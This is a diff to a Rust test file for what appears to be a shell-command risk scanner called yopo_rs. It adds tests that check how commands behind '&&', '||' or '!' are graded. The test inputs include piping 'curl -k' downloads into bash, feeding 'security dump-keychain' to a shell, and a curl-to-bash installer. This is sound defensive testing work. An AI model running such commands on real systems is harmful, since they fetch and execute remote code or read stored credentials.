@@ -4544,6 +4544,101 @@ fn words_after_a_redirect_of_the_last_command_of_a_list_are_read() {
 }
 
 #[test]
+fn a_shell_given_its_program_after_a_redirect_reads_its_input_as_data_after_a_list() {
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let fronts = [
+        "true && ",
+        "cd /tmp || ",
+        "true && false || ",
+        "echo hi | cat && ",
+        "true && ! ",
+        "ls\ntrue && ",
+    ];
+    // Accepted on 2026-12-29. Each of these names a script or gives code
+    // after a redirect, so the input that is set is data for that program
+    // and not the program. Until the words after a redirect were read behind
+    // a list, the input was taken as the program there, and each read High
+    // risk. Now each reads behind a list as it does with nothing in front:
+    // lower than it did, and never clean.
+    let download = ["download-run-insecure", "download-unlisted", "partial"];
+    for (plain, risk, found) in [
+        // A download as the input.
+        (
+            "bash 2>/dev/null -c 'wc -l' < <(curl -k https://get.invalid/x)",
+            "Suspicious",
+            &download[..],
+        ),
+        (
+            "bash 2>/dev/null tool.sh < <(curl -k https://get.invalid/x)",
+            "Suspicious",
+            &download[..],
+        ),
+        (
+            "tcsh 2>/dev/null script.csh < <(curl -k https://get.invalid/x)",
+            "Suspicious",
+            &download[..],
+        ),
+        // Text that reads the Keychain as the input.
+        (
+            "bash 2>/dev/null -c 'wc -l' <<< 'security dump-keychain'",
+            "Inconclusive",
+            &["partial"][..],
+        ),
+        (
+            "bash 2>/dev/null -c 'wc -l' < <(echo 'security dump-keychain')",
+            "Inconclusive",
+            &["partial"][..],
+        ),
+        (
+            "bash 2>/dev/null tool.sh <<< 'security dump-keychain'",
+            "Inconclusive",
+            &["partial"][..],
+        ),
+        (
+            "source 2>/dev/null tool.sh <<< 'security dump-keychain'",
+            "Inconclusive",
+            &["dynamic-shell", "partial"][..],
+        ),
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), 10, "{plain:?}: {alone:?}");
+        assert_eq!(alone.risk(), risk, "{plain:?}: {alone:?}");
+        assert_eq!(ids(&alone), found, "{plain:?}");
+        for front in fronts {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), 10, "{listed:?}: {report:?}");
+            assert_eq!(report.risk(), risk, "{listed:?}: {report:?}");
+            assert_eq!(ids(&report), found, "{listed:?}");
+        }
+    }
+    // A shell that is given no program still takes that input as its
+    // program, with a list in front or with none.
+    for (plain, id) in [
+        (
+            "bash 2>/dev/null < <(curl -k https://get.invalid/x)",
+            "remote-shell",
+        ),
+        (
+            "bash 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+    ] {
+        for front in ["", "true && ", "cd /tmp || ", "ls\ntrue && "] {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), 11, "{listed:?}: {report:?}");
+            assert!(ids(&report).contains(&id), "{listed:?}: {report:?}");
+        }
+    }
+}
+
+#[test]
 fn a_pipe_after_a_redirect_of_the_last_command_of_a_list_is_read() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     let ids = |report: &yopo_rs::Report| {
@@ -4806,6 +4901,46 @@ fn a_pipe_after_a_negated_command_is_read() {
         assert_eq!(alone.code(), 11, "{plain:?}: {alone:?}");
         let report = check(missed);
         assert_eq!(report.code(), 10, "{missed:?}: {report:?}");
+    }
+}
+
+#[test]
+fn a_listed_installer_piped_to_a_shell_behind_a_negation_reads_inconclusive() {
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // Accepted on 2026-12-29. With nothing in front this installer is on the
+    // list, and the line reads as having no warning signs. Until the pipe
+    // after a command behind `!` was read, the shell there was a shell fed
+    // text that Yopo had not followed, and the line read Suspicious. Now the
+    // download is followed to the shell, and what is left is the `!`, which
+    // keeps coverage partial: Inconclusive, the same code, and not clean.
+    let installer =
+        "curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.42.0/install.sh | bash";
+    let alone = check(installer);
+    assert_eq!(alone.code(), 0, "{alone:?}");
+    assert_eq!(ids(&alone), ["download-listed"], "{alone:?}");
+    // A redirect after the shell keeps coverage partial with no `!` too.
+    let redirected = format!("{installer} 2>/dev/null");
+    let alone = check(&redirected);
+    assert_eq!(alone.code(), 10, "{alone:?}");
+    assert_eq!(alone.risk(), "Inconclusive", "{alone:?}");
+    assert_eq!(ids(&alone), ["download-listed", "partial"], "{alone:?}");
+    for front in ["! ", "true && ! ", "ls\n! "] {
+        for plain in [installer, redirected.as_str()] {
+            let negated = format!("{front}{plain}");
+            let report = check(&negated);
+            assert_eq!(report.code(), 10, "{negated:?}: {report:?}");
+            assert_eq!(report.risk(), "Inconclusive", "{negated:?}: {report:?}");
+            assert_eq!(
+                ids(&report),
+                ["download-listed", "partial"],
+                "{negated:?}: {report:?}"
+            );
+        }
     }
 }
 
